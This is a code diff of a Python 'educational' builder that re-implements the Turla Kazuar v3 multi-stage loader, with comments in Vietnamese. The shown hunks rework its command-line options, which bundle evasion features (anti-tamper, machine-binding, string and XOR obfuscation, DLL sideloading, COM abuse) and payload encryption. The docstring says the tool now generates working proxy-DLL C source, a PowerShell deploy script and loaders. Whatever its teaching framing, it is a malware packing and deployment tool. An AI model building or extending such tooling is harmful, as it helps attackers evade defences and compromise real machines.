@@ -1,21 +1,27 @@
 """
-Kazuar v3 Builder — Educational Re-implementation (Yeu cau 2)
+Kazuar v3 Builder — Educational Re-implementation
 
 Mo phong day du flow hoat dong cua Kazuar v3 Loader:
   Stage 0 (Native Loader)  ->  Stage 1 (.NET Loader)  ->  Stage 2 (Payload)
 
-Builder cho phep:
-  - Truyen key ma hoa (seed) de encrypt/decrypt payload
-  - Bat/tat tung flag evasion rieng le (enable/disable)
-  - Generate ra output tuong ung voi cau hinh da chon
+Nguon goc: Dominik Reichel (r136a1.dev) — "Command and Evade"
 
-Nguon: https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/
-POC:   https://github.com/TheEnergyStory/
+Cai tien so voi POC goc:
+  1. Gom 8 evasion flags thanh 3 nhom lon theo kien truc Kazuar v3:
+     --protection    = anti-tamper + machine-binding + string-obfuscation + xor-obfuscation
+     --native-layer  = native XOR three-key (Stage 0 hpbprndiLOC.dll)
+     --deployment    = dll-sideloading + com-abuse + thread-execution
+  2. Builder tao output that (C source, PS1 script, Python loader, string table)
+     thay vi chi xuat metadata/JSON mo ta concept
+  3. Multi-stage encrypt voi random key per stage (independent + chained)
 
 Su dung:
-  python kazuar_builder.py -i payload.bin -o packed.bin --seed "2337973361"
-  python kazuar_builder.py -i payload.bin -o packed.bin --seed "myseed" --evasion enable
-  python kazuar_builder.py -i packed.bin -o unpacked.bin --seed "myseed" -m decrypt
+  python kazuar_builder.py build -i payload.bin -o packed.bin --seed "2337973361"
+  python kazuar_builder.py build -i payload.bin -o packed.bin --evasion enable
+  python kazuar_builder.py build -i payload.bin -o packed.bin --protection enable --native-layer enable
+  python kazuar_builder.py build -i packed.bin -o unpacked.bin -m decrypt --seed "2337973361"
+  python kazuar_builder.py multistage -i s0.bin s1.bin s2.bin -o encrypted/ --chain
+  python kazuar_builder.py hijack -i target.exe
 """
 
 import argparse
@@ -1340,19 +1346,23 @@ def main():
         description="Kazuar v3 Builder — Educational Re-implementation (Yeu cau 2)",
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""Vi du:
-  # Encrypt/decrypt payload (giong Kazuar v3):
+  # Encrypt co ban (chi AES-256-CBC):
   python kazuar_builder.py build -i payload.bin -o packed.bin --seed "2337973361"
+
+  # Bat tat ca evasion (3 nhom):
   python kazuar_builder.py build -i payload.bin -o packed.bin --evasion enable
+
+  # Bat tung nhom rieng le:
+  python kazuar_builder.py build -i payload.bin -o packed.bin --protection enable --native-layer enable
+
+  # Decrypt:
   python kazuar_builder.py build -i packed.bin -o unpacked.bin -m decrypt --seed "2337973361"
 
-  # Encrypt nhieu stage voi random key (gop y POC #1):
-  python kazuar_builder.py multistage -i s0.bin s1.bin s2.bin -o encrypted/
+  # Multi-stage (random key per stage):
   python kazuar_builder.py multistage -i s0.bin s1.bin s2.bin -o encrypted/ --chain
-  python kazuar_builder.py multistage -i encrypted/ -o decrypted/ -m decrypt
 
-  # Phan tich DLL hijack cho EXE (gop y POC #3):
-  python kazuar_builder.py hijack -i target.exe
-  python kazuar_builder.py hijack -i original.dll --proxy proxy.c"""
+  # DLL hijack analysis:
+  python kazuar_builder.py hijack -i target.exe"""
     )
 
     sub = parser.add_subparsers(dest="command")
@@ -1362,15 +1372,14 @@ def main():
     build_cmd.add_argument("-o", "--output", required=True)
     build_cmd.add_argument("-s", "--seed", default="2337973361")
     build_cmd.add_argument("-m", "--mode", choices=["encrypt", "decrypt"], default="encrypt")
-    build_cmd.add_argument("--evasion", choices=["enable", "disable"])
-    build_cmd.add_argument("--xor-obfuscation", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--anti-tamper", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--machine-binding", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--string-obfuscation", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--native-xor", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--dll-sideloading", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--com-abuse", choices=["enable", "disable"], default="disable")
-    build_cmd.add_argument("--thread-execution", choices=["enable", "disable"], default="disable")
+    build_cmd.add_argument("--evasion", choices=["enable", "disable"],
+                           help="Bat/tat TAT CA evasion (3 nhom cung luc)")
+    build_cmd.add_argument("--protection", choices=["enable", "disable"], default="disable",
+                           help="Lop bao ve .NET Loader: anti-tamper + machine-binding + string-obfuscation + header XOR")
+    build_cmd.add_argument("--native-layer", choices=["enable", "disable"], default="disable",
+                           help="Lop XOR Stage 0 (giong hpbprndiLOC.dll): three-key running XOR boc ngoai AES")
+    build_cmd.add_argument("--deployment", choices=["enable", "disable"], default="disable",
+                           help="Trien khai: tao proxy DLL (C source) + COM deploy (PS1) + loader (Python)")
     build_cmd.add_argument("--hijack-dll", default="version.dll",
                            help="DLL target cho sideloading (default: version.dll)")
     build_cmd.add_argument("--deploy-path", default=None,
@@ -1415,20 +1424,20 @@ def main():
 
 
 def _handle_build(args):
-    xor_obf = args.xor_obfuscation == "enable"
-    anti_tamp = args.anti_tamper == "enable"
-    machine_bind = args.machine_binding == "enable"
-    string_obf = args.string_obfuscation == "enable"
-    native_xor = args.native_xor == "enable"
-    dll_sideload = args.dll_sideloading == "enable"
-    com_abuse = args.com_abuse == "enable"
-    thread_exec = args.thread_execution == "enable"
+    protection = args.protection == "enable"
+    native_layer = args.native_layer == "enable"
+    deployment = args.deployment == "enable"
 
     if args.evasion:
         flag = args.evasion == "enable"
-        xor_obf = anti_tamp = machine_bind = flag
-        string_obf = native_xor = flag
-        dll_sideload = com_abuse = thread_exec = flag
+        protection = native_layer = deployment = flag
+
+    # --protection = anti-tamper + machine-binding + string-obfuscation + xor-obfuscation
+    xor_obf = anti_tamp = machine_bind = string_obf = protection
+    # --native-layer = native XOR three-key (Stage 0)
+    native_xor = native_layer
+    # --deployment = dll-sideloading + com-abuse + thread-execution
+    dll_sideload = com_abuse = thread_exec = deployment
 
     if not os.path.isfile(args.input):
         print(f"[!] Khong tim thay: {args.input}")
@@ -1440,12 +1449,10 @@ def _handle_build(args):
     print(f"[*] Mode: {args.mode}")
     print(f"[*] Input: {args.input} ({len(input_data)} bytes)")
     print(f"[*] Seed: \"{args.seed}\"")
-    print(f"[*] Evasion flags:")
-    for name, val in [("xor_obfuscation", xor_obf), ("anti_tamper", anti_tamp),
-                      ("machine_binding", machine_bind), ("string_obfuscation", string_obf),
-                      ("native_xor", native_xor), ("dll_sideloading", dll_sideload),
-                      ("com_abuse", com_abuse), ("thread_execution", thread_exec)]:
-        print(f"      {name:24s} {'ON' if val else 'OFF'}")
+    print(f"[*] Evasion:")
+    print(f"      --protection   {'ON' if protection else 'OFF'}  (anti-tamper, machine-binding, string-obfuscation, header XOR)")
+    print(f"      --native-layer {'ON' if native_layer else 'OFF'}  (three-key running XOR — Stage 0)")
+    print(f"      --deployment   {'ON' if deployment else 'OFF'}  (DLL proxy, COM deploy, thread loader)")
     print()
 
     if args.mode == "encrypt":
@@ -1474,7 +1481,7 @@ def _handle_build(args):
             for gf in generated_files:
                 print(f"      {gf}")
     else:
-        output_data = extract_payload(input_data, args.seed, machine_binding=machine_bind)
+        output_data = extract_payload(input_data, args.seed, machine_binding=protection)
         with open(args.output, "wb") as f:
             f.write(output_data)
         print(f"\n[+] Decrypted: {len(input_data)} -> {len(output_data)} bytes")
